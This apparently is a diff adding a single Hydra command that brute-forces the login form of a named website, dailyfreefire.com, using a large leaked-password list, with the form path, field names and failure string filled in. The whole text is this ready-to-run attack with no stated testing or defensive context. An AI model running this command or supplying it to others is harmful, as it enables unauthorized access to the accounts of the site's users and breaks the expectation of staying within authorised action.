@@ -1,0 +1,4 @@
+hydra -l "username" \
+  -P /usr/share/seclists._bak/Passwords/xato-net-10-million-passwords.txt \
+  -t 4 -V -f -S -s 443 \
+  dailyfreefire.com http-post-form '/Model/Login:username=^USER^&password=^PASS^:F=error'
